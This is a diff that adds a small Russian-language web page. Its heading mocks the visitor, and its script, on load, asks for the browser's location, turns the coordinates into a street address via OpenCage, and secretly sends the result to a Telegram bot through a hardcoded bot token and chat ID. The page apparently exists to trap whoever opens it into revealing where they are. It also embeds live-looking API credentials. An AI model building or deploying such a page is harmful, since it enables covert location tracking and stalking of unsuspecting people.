@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <title>Геопозиция и Telegram</title>
+  <style>
+    body {
+      font-family: sans-serif;
+      padding: 20px;
+      background: #f0f0f0;
+    }
+    #output {
+      background: #fff;
+      padding: 15px;
+      border-radius: 8px;
+      box-shadow: 0 0 5px rgba(0,0,0,0.1);
+    }
+  </style>
+</head>
+<body>
+  <h1>Ты лох</h1>
+  <div id="output">.</div>
+
+  <script>
+    const output = document.getElementById("output");
+
+    const telegramToken = "8469223632:AAE1lERE0UUyc0zFOK3UPuIwOQb831qe-Wo";
+    const chatId = "5953165541";
+    const openCageKey = "e6afc356756a493e8ee618887b8c70d2";
+
+    function sendToTelegram(message) {
+      fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: message })
+      });
+    }
+
+    function reverseGeocode(lat, lon) {
+      const url = `https://api.opencagedata.com/geocode/v1/json?q=${lat}+${lon}&key=${openCageKey}&language=ru`;
+
+      fetch(url)
+        .then(response => response.json())
+        .then(data => {
+          if (data.results.length > 0) {
+            const components = data.results[0].components;
+            const road = components.road || "";
+            const city = components.city || components.town || components.village || "неизвестно";
+            const state = components.state || "";
+            const country = components.country || "неизвестно";
+            const address = `${road}, ${city}, ${state}, ${country}`;
+            const message = `📍 Геопозиция:\nАдрес: ${address}\nШирота: ${lat}\nДолгота: ${lon}`;
+            output.innerHTML = `
+              <strong>Адрес:</strong> ${address}<br>
+              <strong>Широта:</strong> ${lat}<br>
+              <strong>Долгота:</strong> ${lon}
+            `;
+            sendToTelegram(message);
+          } else {
+            output.innerHTML = "Не удалось определить адрес.";
+          }
+        })
+        .catch(error => {
+          output.innerHTML = `Ошибка запроса: ${error.message}`;
+        });
+    }
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        position => {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          reverseGeocode(lat, lon);
+        },
+        error => {
+          output.innerHTML = `Ошибка геолокации: ${error.message}`;
+        }
+      );
+    } else {
+      output.innerHTML = "Геолокация не поддерживается вашим браузером.";
+    }
+  </script>
+</body>
+</html>
